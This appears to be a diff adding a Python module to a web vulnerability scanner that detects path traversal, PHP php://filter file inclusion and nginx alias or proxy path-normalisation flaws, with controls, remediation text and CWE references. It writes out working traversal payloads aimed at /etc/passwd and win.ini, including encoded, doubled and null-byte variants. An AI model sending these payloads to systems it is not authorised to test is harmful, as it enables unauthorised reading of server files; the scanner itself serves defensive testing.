@@ -1,0 +1,311 @@
+"""Path traversal and local file inclusion, proved with world-readable marker files.
+
+``lfi.read``           a parameter that names a file reaches files outside its directory
+``lfi.php_filter``     a PHP include accepts ``php://filter`` (identified on the script already in use)
+``lfi.normalisation``  web server / reverse proxy path normalisation mistakes
+
+The only files ever asked for are ``/etc/passwd`` (no password hashes in it) and
+``windows/win.ini``; evidence keeps one line and the body is dropped from the finding.
+The control asks for the same path below a random directory, so a page that merely reacts to the
+words (a search result, a documentation page, a filter message) is not taken for a file.
+
+Worst case requests, baseline excluded: ``lfi.read`` 13 per point (0 when neither the name nor
+the value suggests a file, usually 3 otherwise), ``lfi.php_filter`` 5 per point and only on PHP,
+``lfi.normalisation`` 18 per host.
+"""
+from __future__ import annotations
+
+import re
+import secrets
+from dataclasses import replace
+from html import escape
+from typing import Callable, Optional
+from urllib.parse import quote, urljoin, urlsplit
+
+from ..compare import Baseline
+from ..http import Req, Resp
+from ..model import Check, CheckInfo
+from ..registry import register
+
+DEPTH = 8
+UP = "../" * DEPTH
+
+_EXT = (r"(?:txt|md|pdf|docx?|xlsx?|csv|xml|json|ya?ml|html?|php\d?|phtml|jspx?|aspx?|inc|tpl|twig|ini|conf|cfg|log|"
+        r"png|jpe?g|gif|svg|webp|ico|css|js|zip|tar|gz|bak|properties|mp[34]|eml)")
+_FILE_VALUE = re.compile(rf"[^?#&<>]{{0,200}}\.{_EXT}", re.I)
+_STRONG = re.compile(r"(?<!pro)file|(?<!x)path|template|include|download|attachment|document", re.I)
+_WEAK = frozenset("page doc docs lang language locale img image src view layout theme skin dir folder inc load read "
+                  "tpl style module conf config log report pdf content".split())
+_NOT_A_PATH = re.compile(r"-?\d+(?:\.\d+)?|true|false|null|[0-9a-f]{8}-[0-9a-f-]{27}|[a-z][a-z0-9+.-]*://.*", re.I | re.S)
+
+_ROOT = re.compile(r"(?<![\w.-])root:[x*!]?:0:0:[^:\r\n<\"\\]{0,80}:/[^:\r\n<\"\\]{0,80}:/[\w./-]{2,60}")
+_WIN = re.compile(r"\[(fonts|extensions|mci extensions|files)\]", re.I)
+
+
+def passwd_line(body: str) -> str:
+    """The root account line of a passwd file, or ''."""
+    m = _ROOT.search(body.replace("\\/", "/"))      # PHP's json_encode escapes slashes
+    return m.group(0) if m else ""
+
+
+def win_ini_line(body: str) -> str:
+    """First section header of a win.ini (two different ones are needed), or ''."""
+    found = list(dict.fromkeys(m.group(1).lower() for m in _WIN.finditer(body)))
+    return f"[{found[0]}]" if len(found) > 1 else ""
+
+
+MARKERS = {"etc/passwd": passwd_line, "windows/win.ini": win_ini_line}
+
+
+def rnd() -> str:
+    return "rv" + secrets.token_hex(5)
+
+
+def trimmed(resp: Resp, body: str) -> Resp:
+    """Copy of ``resp`` that keeps only ``body``: findings must not carry file content."""
+    return replace(resp, body=body)
+
+
+def prove(ctx, build: Callable[[str], Req], target: str, clean: str) -> Optional[dict]:
+    """Ask for ``target`` with ``build``; on a hit run the control and a repeat.
+
+    ``clean`` is baseline text that must not hold the marker. Returns the finding's
+    ``evidence``, ``confidence``, ``request``, ``response`` and ``steps``; None without a hit; an
+    empty dict when the control shows the marker too (the page reacts to words: stop probing).
+    """
+    marker = MARKERS[target]
+    if marker(clean):
+        return None
+    req = build(target)
+    resp = ctx.send(req)
+    line = marker(resp.body) if resp.ok else ""
+    if not line:
+        return None
+    control = build(f"{rnd()}/{target}")
+    other = ctx.send(control)
+    if not other.ok or marker(other.body):
+        return {}
+    again = ctx.send(req)
+    return {"confidence": "confirmed" if again.ok and marker(again.body) == line else "firm",
+            "evidence": f"Response contains the line {line!r} of {target}; the same path below a random "
+                        f"directory and the original request do not.",
+            "request": req, "response": trimmed(resp, line), "steps": [control]}
+
+
+def names_a_file(point) -> str:
+    """'strong', 'weak' or '' - how likely the input is a path, judged without traffic."""
+    value = point.value.strip()
+    if point.kind == "header" or _NOT_A_PATH.fullmatch(value):
+        return ""
+    if _FILE_VALUE.fullmatch(value):
+        return "strong"
+    if point.kind == "path":                          # the segment name says nothing
+        return ""
+    if _STRONG.search(point.name):
+        return "strong"
+    words = {w.lower() for w in re.findall(r"[A-Z]?[a-z]+|[A-Z]+", point.name)}
+    return "weak" if words & _WEAK and len(value) <= 200 else ""
+
+
+def _split(value: str) -> tuple:
+    head, sep, base = value.rpartition("/")
+    return head + sep, base
+
+
+def path_semantics(ctx, point) -> Optional[bool]:
+    """True: equivalent spellings of the path give the same page and a wrong name does not.
+    False: the value matters but is no path. None: the value makes no visible difference."""
+    learned = ctx.baseline(point.request)
+    if learned is None:
+        return False
+    value = point.value
+    base = Baseline(learned.samples, reflected=(value,) if len(value) > 2 else ())
+    folder, name = _split(value)
+
+    def same(text):
+        return base.same(ctx.send(point.build(text)), reflected=(text, quote(text, safe=""), quote(text), escape(text)))
+
+    if not value or same(folder + rnd() + name):
+        return None
+    if same(f"{folder}./{name}"):
+        return True
+    last = folder.rstrip("/").rpartition("/")[2]
+    return same(f"{folder}../{last}/{name}" if last else f"{rnd()}/../{name}")
+
+
+def read_payloads(value: str, windows: bool, full: bool) -> list:
+    """(target, template) pairs, cheapest and most likely first; ``{}`` is the target."""
+    folder, name = _split(value)
+    ext = re.search(r"\.\w{1,5}$", name)
+    unix, win = "etc/passwd", "windows/win.ini"
+    out = [(unix, UP + "{}"), (unix, "/{}"), (win, UP + "{}")]
+    if full:
+        if folder:
+            out.append((unix, folder + UP + "{}"))    # "must start with the expected folder"
+        out += [
+            (unix, "....//" * DEPTH + "{}"),          # filter that removes ../ once
+            (unix, "%2e%2e%2f" * DEPTH + "{}"),       # second URL decoding behind the filter
+            (unix, UP + "{}\0" + (ext.group(0) if ext else "")),   # "must end with .ext"
+            (win, "..\\" * DEPTH + "{}"),
+        ]
+    return sorted(out, key=lambda t: t[0] != win) if windows else out
+
+
+@register
+class FileRead(Check):
+    info = CheckInfo(
+        id="lfi.read", title="Path traversal: file outside the intended directory is returned", scope="point",
+        severity="high", cwe="CWE-22", tags=("injection", "file"), model="nuclei DAST, LFISuite, dotdotpwn, Burp",
+        remediation="Map user input to a fixed list of files. If names must be free, resolve the final path and "
+                    "require it to stay inside the intended directory.",
+        references=("https://owasp.org/www-community/attacks/Path_Traversal",
+                    "https://portswigger.net/web-security/file-path-traversal"))
+
+    def run_point(self, ctx, point, baseline):
+        likely = names_a_file(point)
+        if not likely:
+            return
+        is_path = path_semantics(ctx, point)
+        if is_path is False or (is_path is None and likely == "weak"):
+            return
+        windows = bool(re.search(r"iis|asp\.net|win(32|64|dows)",
+                                 baseline.header("server") + baseline.header("x-powered-by"), re.I))
+        for target, template in read_payloads(point.value, windows, full=bool(is_path)):
+            def build(path, t=template):
+                if "%2f" in t:
+                    path = path.replace("/", "%2f")
+                elif "\\" in t:
+                    path = path.replace("/", "\\")
+                return point.build(t.replace("{}", path))
+            proof = prove(ctx, build, target, baseline.body)
+            if proof:
+                yield self.finding(url=point.request.url, point=point, **proof)
+            if proof is not None:
+                return
+
+
+_B64_PHP = re.compile(r"PD9waHA[gJKN]")               # "<?php" and one white-space byte
+
+
+@register
+class PhpFilter(Check):
+    info = CheckInfo(
+        id="lfi.php_filter", title="PHP file inclusion accepts stream wrappers (php://filter)", scope="point",
+        severity="high", cwe="CWE-98", tags=("injection", "file", "php"), model="LFISuite",
+        remediation="Never build include() or file function arguments from input; choose the file from a fixed list.",
+        references=("https://owasp.org/www-project-web-security-testing-guide/latest/4-Web_Application_Security_Testing/"
+                    "07-Input_Validation_Testing/11.1-Testing_for_File_Inclusion",
+                    "https://www.php.net/manual/en/wrappers.php.php"))
+
+    def run_point(self, ctx, point, baseline):
+        script = urlsplit(point.request.url).path.rpartition("/")[2]
+        is_php = (script.lower().endswith(".php") or point.value.lower().endswith(".php")
+                  or "php" in baseline.header("x-powered-by").lower()
+                  or "PHPSESSID" in "".join(baseline.header_all("set-cookie")) + point.request.header("cookie"))
+        if point.kind == "path" or not is_php or not names_a_file(point) or _B64_PHP.search(baseline.body):
+            return
+        if not script.lower().endswith(".php"):
+            script = "index.php"
+        # Only scripts this request already runs: the included one, then the entry script.
+        for resource in list(dict.fromkeys(r for r in (point.value, script, script[:-4]) if r))[:3]:
+            req = point.build(f"php://filter/convert.base64-encode/resource={resource}")
+            resp = ctx.send(req)
+            if not (resp.ok and _B64_PHP.search(resp.body)):
+                continue
+            control = point.build(f"php://filter/convert.base64-encode/resource={rnd()}")
+            other = ctx.send(control)
+            if not other.ok or _B64_PHP.search(other.body):
+                return
+            again = ctx.send(req)
+            yield self.finding(
+                url=point.request.url, point=point, request=req, response=trimmed(resp, ""), steps=[control],
+                confidence="confirmed" if again.ok and _B64_PHP.search(again.body) else "firm",
+                evidence=f"php://filter/convert.base64-encode on {resource!r}, a script this request already runs, "
+                         "returns base64 text that decodes to '<?php ...' (rest withheld); a random name does not.")
+            return
+
+
+_ASSET = re.compile(r"""(?:src|href)\s*=\s*["']?([^"'\s<>]{1,500})""", re.I)
+_STATIC = re.compile(r"/([\w.-]{1,60})/(?:[\w.~-]{1,100}/){0,8}[\w.~-]{1,150}\.(?:css|js|png|svg|ico|gif|jpe?g|webp|woff2?)")
+_FRONT = re.compile(r"nginx|openresty|apache(?!-coyote)|cloudflare|envoy|haproxy|varnish|caddy|traefik|awselb|litespeed", re.I)
+
+
+def static_files(page_url: str, body: str, limit: int = 2) -> dict:
+    """First-level directory -> path of one static file the page loads from it (same origin)."""
+    here, out = urlsplit(page_url), {}
+    for m in _ASSET.finditer(body[:400_000]):
+        try:
+            u = urlsplit(urljoin(page_url, m.group(1)))
+        except ValueError:
+            continue
+        hit = _STATIC.fullmatch(u.path)
+        if hit and (u.scheme, u.netloc) == (here.scheme, here.netloc) and ".." not in u.path:
+            out.setdefault(hit.group(1), u.path)
+            if len(out) >= limit:
+                break
+    return out
+
+
+@register
+class Normalisation(Check):
+    info = CheckInfo(
+        id="lfi.normalisation", title="Static directory mapping allows climbing one level up (alias off-by-slash)",
+        scope="host", severity="high", cwe="CWE-22", tags=("file", "config", "proxy"), model="Burp, dotdotpwn, nuclei",
+        remediation="nginx: end both the location and its alias with a slash. Proxies: normalise the path (and reject "
+                    "';' path parameters) before routing, and enforce access rules on the backend as well.",
+        references=("https://nginx.org/en/docs/http/ngx_http_core_module.html#alias",
+                    "https://owasp.org/www-community/attacks/Path_Traversal"))
+
+    def run_host(self, ctx, base_url):
+        root = base_url.rstrip("/")
+        url, page = base_url, ctx.send(Req(base_url))
+        where = urljoin(base_url, page.header("location")) if 300 <= page.status < 400 else ""
+        if where.startswith(root + "/"):
+            url, page = where, ctx.send(Req(where))
+        if not page.ok:
+            return
+        files = static_files(url, page.body)
+        for folder, path in files.items():
+            known = ctx.send(Req(root + path))
+            if not known.ok or known.status != 200 or len(known.body) < 20:
+                continue
+            finding = self._climb(ctx, root, folder, path, known)
+            if finding:
+                yield finding
+                return
+        for folder in list(files)[:1]:                # the web server itself: raw and encoded dots
+            for dots in ("../", "%2e%2e/"):
+                proof = prove(ctx, lambda p, d=dots: Req(f"{root}/{folder}/{d * DEPTH}{p}"), "etc/passwd", page.body)
+                if proof:
+                    yield self.finding(url=f"{root}/{folder}/", title="Web server serves files outside its document root",
+                                       **proof)
+                    return
+
+    def _climb(self, ctx, root, folder, path, known):
+        """The known file must come back through "one level up and down again"; the same
+        address with other characters in place of the dots must not work."""
+        def served(u):
+            r = ctx.send(Req(u))
+            return None if not r.ok else r.status == 200 and r.body == known.body
+
+        tries = [(f"/{folder}..{path}", (f"/{folder}.{path}", f"/{folder}{rnd()}{path}"), {})]
+        if _FRONT.search(known.header("server")) or known.header("via"):
+            # Without a front proxy this is ordinary servlet container behaviour, so it is not reported.
+            tries.append((f"/{folder}/..;{path}", (f"/{folder}/.;{path}", f"/{folder}/{rnd()};{path}"), {
+                "severity": "low", "cwe": "CWE-436",
+                "title": "Front proxy and backend disagree on '..;/' in the path",
+                "description": "The front server treats '..;' as an ordinary name, the backend as 'parent directory'. "
+                               "Path based access rules on the front server may be bypassed; check by hand which "
+                               "backend paths become reachable."}))
+        for attack, controls, extra in tries:
+            if not served(root + attack):
+                continue
+            if any(served(root + c) is not False for c in controls):
+                continue
+            confidence = "confirmed" if served(root + attack) else "firm"
+            return self.finding(
+                url=f"{root}/{folder}/", confidence=confidence, request=Req(root + attack), response=trimmed(known, ""),
+                steps=[Req(root + path)] + [Req(root + c) for c in controls],
+                evidence=f"{attack} returns the same {len(known.body)} bytes as {path}; "
+                         f"{' and '.join(controls)} do not.", **extra)
+        return None
